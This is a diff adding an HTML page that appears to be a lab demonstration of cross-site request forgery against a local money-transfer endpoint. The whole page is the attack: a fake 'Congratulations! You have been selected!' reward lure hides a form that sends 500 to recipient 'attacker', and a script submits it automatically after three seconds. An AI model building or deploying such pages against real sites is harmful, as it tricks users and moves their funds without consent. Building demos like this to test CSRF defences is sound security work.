@@ -1,0 +1,68 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Exclusive Offer!</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            margin: 40px;
+        }
+
+        .container {
+            max-width: 450px;
+            padding: 20px;
+            border: 2px solid #007bff;
+            border-radius: 10px;
+            background-color: #eef6ff;
+        }
+
+        h2 {
+            color: #0056b3;
+        }
+
+        button {
+            background-color: #28a745;
+            border: none;
+            padding: 10px 18px;
+            border-radius: 6px;
+            color: white;
+            font-size: 16px;
+            cursor: pointer;
+        }
+
+        button:hover {
+            opacity: 0.9;
+        }
+
+        .small {
+            font-size: 13px;
+            color: #555;
+        }
+    </style>
+</head>
+
+<body>
+
+<div class="container">
+    <h2>🎉 Congratulations! You have been selected!</h2>
+    <p>Click the button below to claim your **VIP Reward**.</p>
+
+    <form action="http://127.0.0.1:8000/transfer-secure/" method="POST" id="attackForm">
+        <input type="hidden" name="recipient" value="attacker">
+        <input type="hidden" name="amount" value="500">
+
+        <button type="submit">Claim Reward</button>
+    </form>
+
+    <p class="small">If you don't click, the system will accept your reward automatically in 3 seconds.</p>
+</div>
+
+<script>
+    // Auto-submit the form after 3 seconds → CSRF attack attempt
+    setTimeout(() => {
+        document.getElementById("attackForm").submit();
+    }, 3000);
+</script>
+
+</body>
+</html>
